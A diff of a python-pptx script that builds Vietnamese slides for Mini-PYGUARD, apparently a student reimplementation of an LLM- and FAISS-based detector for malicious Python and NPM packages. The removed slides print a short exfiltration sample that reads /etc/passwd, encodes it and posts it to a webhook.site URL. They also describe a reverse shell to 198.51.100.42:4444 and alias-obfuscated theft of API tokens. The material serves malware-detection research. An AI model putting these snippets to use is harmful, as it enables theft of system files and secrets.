+    add_card(s4, Inches(0.6), Inches(4.95), Inches(12.13), Inches(1.92),
+             "Bài học rút ra từ Figure 1 (Bản chất của Justifiable Pattern)",
+             [
+                 ("Chuỗi hành vi giống nhau 100%", "get_env_var  →  encode_url_parameters  →  build_http_request  →  open_url_connection."),
+                 ("Khác biệt nằm ở ngữ cảnh (Object & Destination)", "gen_wrappers đọc biến thường (APP_REGION) gửi tới localhost; gmgeoip đọc bí mật (API_TOKEN) tuồn ra tên miền ngoài."),
+                 ("Kết luận", "Công cụ tĩnh truyền thống sẽ báo động giả (FP) trên gen_wrappers. PYGUARD dùng FAISS + RAG để phân biệt chính xác cả hai."),
+             ], ACCENT_AMBER, WHITE, 12.3, 4.0)
 
     # =========================================================================
-    # SLIDE 3: MOTIVATING EXAMPLE (FIGURE 1 TRONG PAPER)
+    # SLIDE 5: PROJECT OBJECTIVES & SCOPE (NATIVE EDITABLE BLOCKS)
     # =========================================================================
-    s3 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s3, BG_LIGHT)
-    add_header(s3, "2. Ví dụ Động lực (Figure 1): Sự tương đồng API gây Báo động giả")
+    s5 = prs.slides.add_slide(blank)
+    set_bg(s5, BG_LIGHT)
+    add_header(s5, "Mục tiêu & Phạm vi thực hiện của Mini-PYGUARD",
+               "Từ nghiên cứu bài báo gốc đến xây dựng hệ thống chạy thực tế và vá 5 giới hạn của tác giả", 5)
 
-    add_card(s3, 0.6, 1.45, 5.4, 5.55, "Mã Độc hại: gmgeoip (v0.0.2) — Đánh cắp dữ liệu", header_color=RED_ACCENT)
-    add_code_box(s3, 0.85, 2.1, 4.9, 2.45, (
-        "import base64, urllib.request, urllib.parse\n\n"
-        "data = '|'.join(open('/etc/passwd').readlines())\n"
-        "enc = base64.b64encode(data.encode())\n"
-        "body = urllib.parse.urlencode({'data': enc}).encode()\n"
-        "urllib.request.urlopen('https://webhook.site/...', body)"
-    ), title="samples/paper_fig1_malicious_gmgeoip.py")
-    add_bullets(s3, 0.85, 4.7, 4.9, 2.15, [
-        "• Nguồn dữ liệu: Đọc file nhạy cảm hệ thống (/etc/passwd).",
-        "• Luồng biến đổi: Mã hóa Base64 -> URL-encode TRƯỚC khi gửi.",
-        "• Đích đến: Máy chủ thu thập ngoại vi (webhook.site).",
-        "• Bản chất: Exfiltration (Rò rỉ thông tin nhạy cảm) -> MALICIOUS."
-    ], font_size=13)
+    add_card(s5, Inches(0.6), Inches(1.38), Inches(5.9), Inches(3.34),
+             "Phần 1: Tái lập trọn vẹn lõi PYGUARD",
+             [
+                 ("AST Alias Extractor", "Phân tích AST, tự động phân giải bí danh (import os as x)."),
+                 ("Chuẩn hóa 3 Taxonomy", "Action, Object, Intention + Hybrid Rule & Gemini Auto-Retry."),
+                 ("PrefixSpan (Algorithm 1)", "Đủ 3 pha (Deterministic, Justifiable, Set Cover) đạt phủ 100%."),
+                 ("Dual FAISS & Package", "Vector 3072-d (gemini-embedding-001) + quét PyPI & NPM."),
+             ], ACCENT_BLUE, WHITE, 12.5, 3.5)
 
-    mid_box = add_card(
-        s3, 6.15, 2.5, 1.05, 3.4, "", bg_color=RGBColor(254, 243, 199), border_color=AMBER_ACCENT
-    )
-    tf_mid = mid_box.text_frame
-    tf_mid.word_wrap = True
-    p_m = tf_mid.paragraphs[0]
-    p_m.text = "CÙNG\nAPI\n---\nurlencode\n+\nb64encode\n+\nHTTP Req"
-    p_m.font.size = Pt(11)
-    p_m.font.bold = True
-    p_m.font.color.rgb = AMBER_ACCENT
-    p_m.alignment = PP_ALIGN.CENTER
+    add_card(s5, Inches(6.83), Inches(1.38), Inches(5.9), Inches(3.34),
+             "Phần 2: Mở rộng 5 lớp phòng thủ vượt bài báo gốc",
+             [
+                 ("Ext #1 Supply-Chain", "Bắt Dependency Confusion, Remote Repo & Binary/Script."),
+                 ("Ext #2 Prompt Sanitizer", "Gọt comment/docstring bằng AST + lọc README + Hardening."),
+                 ("Ext #3 Cross-File Graph", "Nối chuỗi hành vi xuyên file đánh bại Split-Payload."),
+                 ("Ext #4 & #5 Adapter/Học", "NPM Adapter, AST Grounding chặn ảo giác & tự học --learn."),
+             ], ACCENT_GREEN, WHITE, 12.5, 3.5)
 
-    add_card(s3, 7.35, 1.45, 5.4, 5.55, "Mã Hợp lệ: gen_wrappers (v0.7.1) — Bị báo nhầm!", header_color=TEAL_ACCENT)
-    add_code_box(s3, 7.6, 2.1, 4.9, 2.45, (
-        "import base64, os, urllib.parse, urllib.request\n\n"
-        "port = os.environ.get('PORT_CMFY', '8889')\n"
-        "q = urllib.parse.urlencode({'filename': fname})\n"
-        "resp = urllib.request.urlopen(f'http://localhost:{port}/view?{q}')\n"
-        "return base64.b64encode(resp.read()).decode('utf-8')"
-    ), title="samples/paper_fig1_benign_gen_wrappers.py")
-    add_bullets(s3, 7.6, 4.7, 4.9, 2.15, [
-        "• Bandit4Mal, GuardDog, OSSGadget đều báo độc hại (False Positive)!",
-        "• Nguồn dữ liệu: Chỉ đọc biến cấu hình cổng nội bộ (PORT_CMFY).",
-        "• Đích đến & Luồng: Tải ảnh từ localhost rồi mới mã hóa Base64 để hiển thị.",
-        "• Bản chất: Xử lý ảnh cục bộ hợp lệ -> BENIGN."
-    ], font_size=13)
+    # Editable diagram blocks (Slide 5)
+    add_diag_box(s5, Inches(0.6), Inches(4.92), Inches(3.7), Inches(1.95),
+                 "LÕI PYGUARD (USENIX '26)",
+                 ["AST Alias + 3 Taxonomy (A, O, I)", "PrefixSpan + Dual FAISS 3072-d", "Quét Package PyPI & NPM"],
+                 ACCENT_BLUE, SOFT_BLUE, 13.5, 12)
+    plus_tb = s5.shapes.add_textbox(Inches(4.35), Inches(5.55), Inches(0.45), Inches(0.65))
+    pp = plus_tb.text_frame.paragraphs[0]
+    pp.text = "+"
+    pp.alignment = PP_ALIGN.CENTER
+    pp.font.name = FONT_MAIN
+    pp.font.size = Pt(30)
+    pp.font.bold = True
+    pp.font.color.rgb = NAVY_DARK
+
+    add_diag_box(s5, Inches(4.85), Inches(4.92), Inches(3.85), Inches(1.95),
+                 "5 LỚP PHÒNG THỦ MỞ RỘNG",
+                 ["Ext #1 Supply-Chain | #2 Sanitizer", "Ext #3 Cross-File | #4 NPM Adapter", "Ext #5 Grounding & --learn"],
+                 ACCENT_AMBER, SOFT_AMBER, 13.5, 12)
+    add_diag_arrow(s5, Inches(8.8), Inches(5.76), Inches(0.32), Inches(0.3), NAVY_DARK)
+    add_diag_box(s5, Inches(9.21), Inches(4.92), Inches(3.52), Inches(1.95),
+                 "KẾT QUẢ MINI-PYGUARD",
+                 ["13/13 Mẫu (100% Acc)", "7/7 Gói (0 FP / 0 FN)", "FAISS tự học: 18 ca"],
+                 ACCENT_GREEN, SOFT_GREEN, 13.5, 12.5)
 
     # =========================================================================
-    # SLIDE 4: TỔNG QUAN KIẾN TRÚC PYGUARD & 4 ĐÓNG GÓP
+    # SLIDE 6: OVERALL ARCHITECTURE
     # =========================================================================
-    s4 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s4, BG_LIGHT)
-    add_header(s4, "3. Kiến trúc Tổng thể PYGUARD & 4 Đóng góp Khoa học (Contributions)")
+    s6 = prs.slides.add_slide(blank)
+    set_bg(s6, BG_LIGHT)
+    add_header(s6, "Kiến trúc tổng thể Mini-PYGUARD",
+               "Pipeline 5 tầng kết hợp phân tích tĩnh AST, khai phá mẫu, FAISS Vector Store và LLM RAG", 6)
 
     stages = [
-        ("STAGE 1: Behavior Pattern Mining",
-         "Quét 18,137 gói PyPI bằng 4 công cụ tĩnh -> Trích xuất ngữ cảnh -> Khai phá phân cấp PrefixSpan (Algorithm 1) -> 304 Patterns.",
-         NAVY_DARK),
-        ("STAGE 2: LLM Semantic Abstraction",
-         "Trừu tượng hóa lệnh gọi API & mã làm rối thành bộ ba (Action, Object, Intention) dựa trên 327 nhãn Taxonomy bằng LLM.",
-         BLUE_ACCENT),
-        ("STAGE 3: Knowledge-Driven Detection",
-         "Kết hợp đối sánh mẫu tất định (278 Deterministic) với suy luận ngữ cảnh RAG (26 Justifiable) để loại bỏ False Positives.",
-         TEAL_ACCENT)
-    ]
-    for idx, (st_title, st_desc, st_color) in enumerate(stages):
-        left_pos = 0.6 + idx * 4.15
-        add_card(s4, left_pos, 1.45, 3.9, 2.2, st_title, header_color=st_color)
-        add_bullets(s4, left_pos + 0.15, 2.05, 3.6, 1.5, [st_desc], font_size=13)
-
-    add_card(s4, 0.6, 3.95, 12.15, 3.05, "4 Đóng góp Chính của Công bố & Phạm vi Đồ án Lựa chọn", header_color=NAVY_DARK)
-    add_bullets(s4, 0.85, 4.55, 11.6, 2.3, [
-        "• Contribution 1 (Empirical Pattern Mining): Phân tích thất bại trên 18,137 gói PyPI, rút trích 304 mẫu hành vi phân biệt (278 Deterministic, 26 Justifiable).",
-        "• [TRỌNG TÂM ĐỒ ÁN] Contribution 2 (LLM-Driven Semantic Behavioral Abstraction): Chuyển đổi thao tác chương trình cụ thể thành bộ ba hành vi ngữ nghĩa chuẩn hóa, nhận diện xuyên qua biến thể cú pháp và làm rối mã (Aliasing/Obfuscation).",
-        "• [MỞ RỘNG ĐỒ ÁN] Contribution 3 (RAG-Enhanced Detection Framework): Tích hợp tri thức 2 tầng (Distinction Rules + Case Knowledge) đạt độ chính xác 99.50%, chỉ 2 False Positives (so với 1,927–2,117 của công cụ cũ) và 98.28% trên mã làm rối.",
-        "• Contribution 4 (Real-world & Cross-ecosystem Impact): Phát hiện 219 gói độc hại mới trên PyPI (được PyPI xác nhận gỡ bỏ) và đạt 98.07% trên NPM."
-    ], font_size=13)
-
-    # =========================================================================
-    # SLIDE 5: TRIỂN KHAI NGỮ CẢNH TẤN CÔNG
-    # =========================================================================
-    s5 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s5, BG_LIGHT)
-    add_header(s5, "4. Triển khai Ngữ cảnh Tấn công (Attack Scenarios) trong Đồ án")
-
-    scenarios = [
-        ("Kịch bản 1: Đánh cắp Biến môi trường qua biến thể Thư viện Mạng",
-         "• File: malicious_variant_a.py (requests.post) & malicious_variant_b.py (urllib.request)\n"
-         "• Hành vi: Thu thập khóa bí mật API_TOKEN từ môi trường và gửi ra máy chủ thu thập.\n"
-         "• Mục tiêu: Chứng minh các cách cài đặt API khác nhau đều hội tụ về cùng chuỗi hành vi ngữ nghĩa.",
-         RED_ACCENT),
-        ("Kịch bản 2: Đọc trộm File Hệ thống & Mã hóa Đa tầng (Paper Figure 1)",
-         "• File: paper_fig1_malicious_gmgeoip.py vs. paper_fig1_benign_gen_wrappers.py\n"
-         "• Hành vi: Đọc /etc/passwd -> Base64 Encode -> URL Encode -> gửi tới webhook.site.\n"
-         "• Mục tiêu: Kiểm chứng khả năng phân biệt ranh giới mong manh giữa mã độc và mã hợp lệ có cùng API.",
-         AMBER_ACCENT),
-        ("Kịch bản 3: Né tránh Phát hiện bằng Import Aliasing & Nested Calls",
-         "• File: malicious_obfuscated_alias.py\n"
-         "• Hành vi: Đặt bí danh 1 ký tự (import os as _o, urllib.request as _r) và lồng hàm _r.urlopen(_r.Request(...)).\n"
-         "• Mục tiêu: Vô hiệu hóa bộ lọc Regex tĩnh, thử thách khả năng giải mã Alias & suy luận luồng dữ liệu của Gemini.",
-         BLUE_ACCENT),
-        ("Kịch bản 4: Thiết lập Kết nối Ngược (Deterministic Reverse Shell)",
-         "• File: malicious_reverse_shell.py\n"
-         "• Hành vi: Mở socket TCP tới máy chủ C2 (198.51.100.42:4444) và gắn luồng I/O vào tiến trình /bin/sh -i.\n"
-         "• Mục tiêu: Kiểm thử luồng bắt nhanh tất định (Deterministic Malicious-Only) không tốn truy vấn RAG.",
-         NAVY_DARK)
+        ("STAGE 0", "Audit & Sanitizer\n(Ext #1, #2, #4)", "Quét Dependency Confusion,\nBinary/Script, NPM hooks\n& gọt Prompt Injection", ACCENT_AMBER),
+        ("STAGE 1", "AST / JS\nExtractor", "Phân giải bí danh (alias),\nbóc tách API nhạy cảm\ntheo đúng thứ tự thực thi", ACCENT_BLUE),
+        ("STAGE 2", "LLM Mapper &\nAST Grounding", "Ánh xạ bộ ba (A, O, I)\nqua 3 Taxonomy + chặn\nảo giác (Ext #5A)", ACCENT_BLUE),
+        ("STAGE 3", "PrefixSpan &\nCross-File", "Đối khớp mẫu P_opt &\nnối chuỗi hành vi xuyên\nnhiều file (Ext #3)", ACCENT_BLUE),
+        ("STAGE 4", "Dual FAISS &\nRAG Verifier", "Truy xuất Top-K (3072d)\n+ suy luận ngữ cảnh &\ntự học --learn (Ext #5B)", ACCENT_GREEN),
     ]
 
-    positions = [(0.6, 1.45), (6.8, 1.45), (0.6, 4.35), (6.8, 4.35)]
-    for (title, body, color), (x, y) in zip(scenarios, positions):
-        add_card(s5, x, y, 5.9, 2.65, title, header_color=color)
-        add_bullets(s5, x + 0.2, y + 0.6, 5.5, 1.9, body.split("\n"), font_size=13)
+    x = Inches(0.55)
+    w = Inches(2.28)
+    for idx, (tag, name, desc, col) in enumerate(stages):
+        box = s6.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, x, Inches(1.85), w, Inches(3.25))
+        box.adjustments[0] = 0.06
+        box.fill.solid()
+        box.fill.fore_color.rgb = WHITE
+        box.line.color.rgb = col
+        box.line.width = Pt(1.8)
+
+        add_badge(s6, x + Inches(0.25), Inches(2.02), w - Inches(0.5), Inches(0.36), tag, col, WHITE, 11)
+
+        ntb = s6.shapes.add_textbox(x + Inches(0.12), Inches(2.52), w - Inches(0.24), Inches(0.75))
+        ntb.text_frame.word_wrap = True
+        np_ = ntb.text_frame.paragraphs[0]
+        np_.text = name
+        np_.alignment = PP_ALIGN.CENTER
+        np_.font.name = FONT_MAIN
+        np_.font.size = Pt(14)
+        np_.font.bold = True
+        np_.font.color.rgb = NAVY_DARK
+
+        dtb = s6.shapes.add_textbox(x + Inches(0.12), Inches(3.38), w - Inches(0.24), Inches(1.5))
+        dtb.text_frame.word_wrap = True
+        dp = dtb.text_frame.paragraphs[0]
+        dp.text = desc
+        dp.alignment = PP_ALIGN.CENTER
+        dp.font.name = FONT_MAIN
+        dp.font.size = Pt(11.8)
+        dp.font.color.rgb = SLATE_TEXT
+
+        if idx < len(stages) - 1:
+            add_diag_arrow(s6, x + w + Inches(0.04), Inches(3.32), Inches(0.2), Inches(0.28), SLATE_MUTED)
+
+        x += w + Inches(0.28)
+
+    add_card(s6, Inches(0.55), Inches(5.42), Inches(12.23), Inches(1.36),
+             "Cơ chế vận hành thực tế",
+             [
+                 ("Mô hình ngôn ngữ & Embedding", "Google GenAI SDK (gemini-3.5-flash-lite + gemini-embedding-001 3072 chiều), tự động retry với Exponential Backoff khi gặp lỗi 429/503."),
+                 ("Đầu ra minh bạch", "Xuất báo cáo JSON chi tiết vào output/ gồm chuỗi hành vi, cảnh báo Supply-Chain/Injection, đồ thị xuyên file và lý do giải thích."),
+             ], NAVY_DARK, WHITE, 12.2, 3.5)
 
     # =========================================================================
-    # SLIDE 6: KIẾN TRÚC HỆ THỐNG MINI-PYGUARD (CẬP NHẬT MỚI NHẤT)
+    # SLIDE 7: BEHAVIORAL ABSTRACTION & PREFIXSPAN (NATIVE EDITABLE BLOCKS)
     # =========================================================================
-    s6 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s6, BG_LIGHT)
-    add_header(s6, "5. Thiết kế Kiến trúc Hệ thống Thực nghiệm Mini-PYGUARD")
+    s7 = prs.slides.add_slide(blank)
+    set_bg(s7, BG_LIGHT)
+    add_header(s7, "Trừu tượng hóa hành vi & Khai phá mẫu (Contrib 1 & 2)",
+               "Chuẩn hóa mã nguồn về chuỗi hành vi và khai phá tập mẫu tối ưu bằng thuật toán PrefixSpan", 7)
 
-    add_code_box(s6, 0.6, 1.45, 4.65, 5.55, (
-        "mini-pyguard/\n"
-        "├── .env                      # GEMINI_API_KEY & MODEL\n"
-        "├── requirements.txt          # google-genai, dotenv\n"
-        "├── knowledge/\n"
-        "│   ├── taxonomy.json         # Action Taxonomy (11 nhóm)\n"
-        "│   ├── object_classification.json    # Object Taxonomy\n"
-        "│   ├── intention_classification.json # Intention Taxonomy\n"
-        "│   └── patterns.json         # Dual-Layer Knowledge Base\n"
-        "├── samples/                  # 13 Benign/Malicious Files\n"
-        "└── src/\n"
-        "    ├── config.py             # gemini-3.5-flash-lite\n"
-        "    ├── extractor.py          # Stage 1: Alias-Aware AST\n"
-        "    ├── taxonomy.py           # 3-Taxonomy Loader\n"
-        "    ├── llm_mapper.py         # Stage 2: Triple Extractor\n"
-        "    ├── pattern_matcher.py    # Stage 3: Subsequence Match\n"
-        "    ├── rag_verifier.py       # Stage 4: RAG Reasoning\n"
-        "    └── main.py               # CLI & Benchmark Runner"
-    ), title="Cấu trúc Dự án Mini-PYGUARD (Đồng bộ 3 Taxonomy)", font_size=10)
+    add_card(s7, Inches(0.6), Inches(1.38), Inches(5.9), Inches(3.34),
+             "Bộ ba hành vi (Action, Object, Intention)",
+             [
+                 ("Action Taxonomy", "Chuẩn hóa API đa dạng (os.getenv, process.env → get_env_var)."),
+                 ("Object Taxonomy", "Phân biệt cấu hình thường (APP_REGION) với bí mật (API_TOKEN)."),
+                 ("Intention Taxonomy", "Gán mục đích (config_retrieval vs. credential_harvesting)."),
+                 ("Chống che giấu", "AST phân giải alias (import os as x → os.getenv) trước ánh xạ."),
+             ], ACCENT_BLUE, WHITE, 12.5, 3.5)
 
-    add_card(s6, 5.5, 1.45, 7.25, 5.55, "Luồng Xử lý 4 Giai đoạn & Cơ chế Ổn định API", header_color=NAVY_DARK)
-    add_bullets(s6, 5.75, 2.08, 6.8, 4.8, [
-        "1. Stage 1 — Alias-Aware AST Extractor (src/extractor.py):\n"
-        "   Phân tích tĩnh không thực thi mã, giải mã import ... as ... & getattr, duyệt post-order bảo toàn thứ tự hàm lồng nhau, khử nhiễu .encode()/.decode().",
-        "2. Stage 2 — Behavioral Triple Mapper (src/llm_mapper.py — Contribution 2):\n"
-        "   Trích xuất bộ ba chuẩn (Action, Object, Intention) theo 3 bảng phân loại bằng chế độ Hybrid hoặc --force-llm với gemini-3.5-flash-lite.",
-        "3. Stage 3 — Subsequence Pattern Matching (src/pattern_matcher.py):\n"
-        "   Đối sánh chuỗi con bảo toàn thứ tự (không yêu cầu liền kề) chống kỹ thuật chèn mã rác (junk code insertion).",
-        "4. Stage 4 — Knowledge-Driven RAG Verifier (src/rag_verifier.py — Contribution 3):\n"
-        "   Phán quyết tức thì cho Deterministic Patterns; kích hoạt RAG với Distinction Rules & Reference Cases cho Justifiable Patterns.",
-        "• Độ ổn định (Resilience): Tích hợp Auto-Retry Exponential Backoff (2s->4s->8s) và Deterministic Fallback khi API gặp lỗi quá tải tạm thời 503/429."
-    ], font_size=12.5)
+    add_card(s7, Inches(6.83), Inches(1.38), Inches(5.9), Inches(3.34),
+             "Khai phá phân cấp PrefixSpan (Algorithm 1)",
+             [
+                 ("Pha 1 – Deterministic", "Chuỗi xuất hiện độc quyền ở tập Mã độc hoặc tập Sạch."),
+                 ("Pha 2 – Justifiable", "Chuỗi vùng xám có ở cả hai tập cần suy luận ngữ cảnh."),
+                 ("Pha 3 – Set Cover", "Rút gọn thành tập tối ưu P_opt đảm bảo độ phủ tối đa."),
+                 ("Kết quả thực nghiệm", "Đạt độ phủ 100.0% (45 mẫu thô → 6 mẫu P_opt)."),
+             ], ACCENT_GREEN, WHITE, 12.5, 3.5)
 
-    # =========================================================================
-    # SLIDE 7: CHI TIẾT CONTRIBUTION 2 (TRIPLE EXTRACTION LOG THẬT)
-    # =========================================================================
-    s7 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s7, BG_LIGHT)
-    add_header(s7, "6. Triển khai Contribution 2: Bộ ba Hành vi (Action, Object, Intention)")
-
-    add_card(s7, 0.6, 1.45, 5.75, 5.5, "Trừu tượng hóa Ngữ nghĩa & Theo vết Luồng Dữ liệu", header_color=BLUE_ACCENT)
-    add_bullets(s7, 0.85, 2.08, 5.3, 4.7, [
-        "• Chuẩn hóa 3 chiều như Repo gốc (triple_analyzer.py):\n"
-        "  Mỗi thao tác code được ánh xạ thành bộ ba (Action, Object, Intention) giúp phân biệt rõ bản chất ngay từ Stage 2.",
-        "• Đối chứng Object & Intention trên cùng chuỗi API:\n"
-        "  - Đọc API_TOKEN -> (get_env_var, sensitive_env_credential, credential_harvesting)\n"
-        "  - Đọc PORT_CMFY -> (get_env_var, config_env_variable, config_retrieval)",
-        "• Khả năng truy ngược luồng dữ liệu (Data-flow Reasoning):\n"
-        "  Ở dòng 8 (_p.urlencode({'k': secret})), Gemini tự nhận diện biến secret xuất phát từ API_TOKEN ở dòng 7 để gán đúng Object = sensitive_env_credential.",
-        "• Bất biến trước Alias & Obfuscation:\n"
-        "  Khôi phục chính xác _o.getenv, _p.urlencode, _r.Request, _r.urlopen theo đúng thứ tự thực thi."
-    ], font_size=12.8)
-
-    add_card(s7, 6.6, 1.45, 6.15, 5.5, "Log Chạy Thật: malicious_obfuscated_alias.py (--force-llm)", header_color=NAVY_DARK)
-    add_code_box(s7, 6.82, 2.08, 5.7, 4.7, (
-        "[1] Line 7: os.getenv (resolved from alias _o.getenv)\n"
-        "    Code  : _o.getenv('API_TOKEN')\n"
-        "    Triple: (get_env_var, sensitive_env_credential,\n"
-        "             credential_harvesting) [conf=0.95]\n\n"
-        "[2] Line 8: urllib.parse.urlencode (from _p.urlencode)\n"
-        "    Code  : _p.urlencode({'k': secret})\n"
-        "    Triple: (encode_url_parameters, sensitive_env_credential,\n"
-        "             credential_harvesting) [conf=0.95]\n\n"
-        "[3] Line 9: urllib.request.Request (from _r.Request)\n"
-        "    Triple: (build_http_request, network_request_object,\n"
-        "             request_preparation) [conf=0.95]\n\n"
-        "[4] Line 9: urllib.request.urlopen (from _r.urlopen)\n"
-        "    Triple: (open_url_connection, external_endpoint_url,\n"
-        "             external_data_submission) [conf=0.95]\n\n"
-        "=> Sequence: get_env_var -> encode_url_parameters\n"
-        "             -> build_http_request -> open_url_connection"
-    ), title="Output thực tế từ gemini-3.5-flash-lite", font_size=9.8)
+    # Editable diagram blocks (Slide 7)
+    s7_boxes = [
+        ("1. CODE CÓ ALIAS", ["import os as x", "x.getenv('API_TOKEN')", "requests.post(url)"], NAVY_DARK, WHITE),
+        ("2. BỘ BA (A, O, I)", ["A: get_env_var", "O: sensitive_cred", "I: cred_harvesting"], ACCENT_BLUE, SOFT_BLUE),
+        ("3. PREFIXSPAN", ["Pha 1: Deterministic", "Pha 2: Justifiable", "Pha 3: Greedy Cover"], ACCENT_AMBER, SOFT_AMBER),
+        ("4. TẬP MẪU P_opt", ["45 thô → 6 P_opt", "Độ phủ: 100.0%", "mined_patterns.json"], ACCENT_GREEN, SOFT_GREEN),
+    ]
+    bx = Inches(0.6)
+    bw = Inches(2.75)
+    for idx, (t, ls, bcol, fcol) in enumerate(s7_boxes):
+        add_diag_box(s7, bx, Inches(4.92), bw, Inches(1.95), t, ls, bcol, fcol, 13, 12)
+        if idx < len(s7_boxes) - 1:
+            add_diag_arrow(s7, bx + bw + Inches(0.06), Inches(5.76), Inches(0.25), Inches(0.28), ACCENT_BLUE)
+        bx += bw + Inches(0.37)
 
     # =========================================================================
-    # SLIDE 8: CHI TIẾT CONTRIBUTION 3 (DUAL-LAYER KNOWLEDGE & RAG)
+    # SLIDE 8: DUAL FAISS & RAG VERIFIER (NATIVE EDITABLE BLOCKS)
     # =========================================================================
-    s8 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s8, BG_LIGHT)
-    add_header(s8, "7. Mở rộng Contribution 3: Suy luận Ngữ cảnh dựa trên Tri thức (RAG)")
+    s8 = prs.slides.add_slide(blank)
+    set_bg(s8, BG_LIGHT)
+    add_header(s8, "Truy xuất FAISS & Suy luận RAG (Contrib 3)",
+               "Kết hợp kho tri thức vector hai chỉ mục và suy luận ngữ cảnh để loại bỏ báo động giả", 8)
 
-    add_card(s8, 0.6, 1.45, 5.9, 5.5, "Cơ sở Tri thức 2 Tầng: Deterministic vs. Justifiable", header_color=TEAL_ACCENT)
-    add_bullets(s8, 0.85, 2.08, 5.4, 4.7, [
-        "• Tầng 1 — Pattern Knowledge (knowledge/patterns.json):\n"
-        "  - Deterministic Patterns (Tất định): Xuất hiện độc quyền 100% ở một lớp (vd: reverse_shell_establishment -> MALICIOUS ngay lập tức; standalone_file_reading -> BENIGN). Không tốn truy vấn LLM ở Stage 4.\n"
-        "  - Justifiable Patterns (Vùng xám): Xuất hiện ở cả gói tốt và xấu (vd: get_env_var -> encode_url_parameters -> open_url_connection), bắt buộc đi kèm Distinction Rules.",
-        "• Tầng 2 — Case Knowledge (Reference Implementations):\n"
-        "  - Lưu các ca mẫu đối chứng Benign Cases (gen_wrappers) và Malicious Cases (gmgeoip) để làm ngữ cảnh Few-shot cho Gemini.",
-        "• Tại sao cần kết hợp Contrib 2 + Contrib 3?\n"
-        "  Contrib 2 phá lớp vỏ cú pháp/obfuscation (chống False Negative); Contrib 3 phân xử ý đồ ngữ cảnh (triệt tiêu False Positive)."
-    ], font_size=12.8)
+    add_card(s8, Inches(0.6), Inches(1.38), Inches(5.9), Inches(3.34),
+             "Dual FAISS Vector Store (3072 chiều)",
+             [
+                 ("seq.index", "Mã hóa chuỗi hành vi đo độ tương đồng cấu trúc sim_s."),
+                 ("code.index", "Mã hóa ngữ cảnh code đo độ tương đồng ngữ nghĩa sim_c."),
+                 ("Truy xuất Top-K", "Tính 0.5·sim_s + 0.5·sim_c, lấy Top-K Sạch & Mã độc gần nhất."),
+                 ("Bền bỉ & linh hoạt", "Dùng gemini-embedding-001 (3072d), có Local Hash Fallback."),
+             ], ACCENT_BLUE, WHITE, 12.5, 3.5)
 
-    add_card(s8, 6.8, 1.45, 5.95, 5.5, "Đối chứng Phán quyết của RAG Verifier trên Figure 1", header_color=NAVY_DARK)
-    add_code_box(s8, 7.05, 2.08, 5.45, 2.25, (
-        "File: paper_fig1_benign_gen_wrappers.py\n"
-        "Matched: [JUSTIFIABLE] env_collection_then_request\n"
-        "Verdict: BENIGN (Confidence: 0.99)\n"
-        "Reasoning: Retrieves local config (PORT_CMFY) solely to\n"
-        "define localhost port. Query carries normal filename data,\n"
-        "matching the benign reference case from Figure 1."
-    ), title="Khử Báo động giả (False Positive Elimination)")
+    add_card(s8, Inches(6.83), Inches(1.38), Inches(5.9), Inches(3.34),
+             "Quy trình ra quyết định 2 nhánh",
+             [
+                 ("Nhánh nhanh", "Khớp malicious_only → MALICIOUS ngay; benign ngắn → BENIGN."),
+                 ("Nhánh sâu (RAG)", "Kích hoạt cho mẫu Justifiable hoặc chuỗi hành vi mới."),
+                 ("Đối chiếu đa nguồn", "Code + README.md + Distinction Rules + Top-K từ FAISS."),
+                 ("Hiệu quả chứng minh", "2captcha_python → BENIGN (0 FP); paquete-malicioso → MALICIOUS."),
+             ], ACCENT_GREEN, WHITE, 12.5, 3.5)
 
-    add_code_box(s8, 7.05, 4.48, 5.45, 2.25, (
-        "File: paper_fig1_malicious_gmgeoip.py\n"
-        "Matched: [JUSTIFIABLE] file_read_encode_and_exfiltrate\n"
-        "Verdict: MALICIOUS (Confidence: 1.00)\n"
-        "Reasoning: Reads sensitive system file '/etc/passwd',\n"
-        "encodes via Base64 & URL encoding, and exfiltrates to\n"
-        "external webhook ('https://webhook.site/67e7-4f-b4e')."
-    ), title="Bắt chính xác Mã độc (True Positive Detection)")
+    # Editable diagram blocks (Slide 8)
+    add_diag_box(s8, Inches(0.6), Inches(4.92), Inches(2.45), Inches(1.95),
+                 "VÙNG XÁM", ["Justifiable hoặc", "Chuỗi hành vi mới", "(Seq + Code)"],
+                 NAVY_DARK, WHITE, 13, 12)
+    add_diag_arrow(s8, Inches(3.11), Inches(5.26), Inches(0.24), Inches(0.24), ACCENT_BLUE)
+    add_diag_arrow(s8, Inches(3.11), Inches(6.28), Inches(0.24), Inches(0.24), ACCENT_BLUE)
+
+    add_diag_box(s8, Inches(3.41), Inches(4.92), Inches(2.85), Inches(0.92),
+                 "seq.index (3072d)", ["Đo tương đồng sim_s"], ACCENT_BLUE, SOFT_BLUE, 12.5, 11.5)
+    add_diag_box(s8, Inches(3.41), Inches(5.95), Inches(2.85), Inches(0.92),
+                 "code.index (3072d)", ["Đo ngữ cảnh sim_c"], ACCENT_BLUE, SOFT_BLUE, 12.5, 11.5)
+
+    add_diag_arrow(s8, Inches(6.32), Inches(5.26), Inches(0.24), Inches(0.24), ACCENT_BLUE)
+    add_diag_arrow(s8, Inches(6.32), Inches(6.28), Inches(0.24), Inches(0.24), ACCENT_BLUE)
+
+    add_diag_box(s8, Inches(6.62), Inches(4.92), Inches(2.9), Inches(1.95),
+                 "TRUY XUẤT TOP-K", ["0.5·sim_s + 0.5·sim_c", "Top-K Sạch & Mã độc", "+ README + Rules"],
+                 ACCENT_AMBER, SOFT_AMBER, 13, 12)
+    add_diag_arrow(s8, Inches(9.58), Inches(5.76), Inches(0.24), Inches(0.28), ACCENT_GREEN)
+    add_diag_box(s8, Inches(9.88), Inches(4.92), Inches(2.85), Inches(1.95),
+                 "GEMINI RAG", ["2captcha → BENIGN", "paquete → MALICIOUS", "0 False Positive"],
+                 ACCENT_GREEN, SOFT_GREEN, 13, 12)
 
     # =========================================================================
-    # SLIDE 9: BẢNG KẾT QUẢ THỰC NGHIỆM TRÊN 13 MẪU
+    # SLIDE 9: 5 LIMITATIONS -> 5 EXTENSIONS OVERVIEW
     # =========================================================================
-    s9 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s9, BG_LIGHT)
-    add_header(s9, "8. Kết quả Thực nghiệm Toàn diện trên Tập Mẫu (13/13 — 100% Accuracy)")
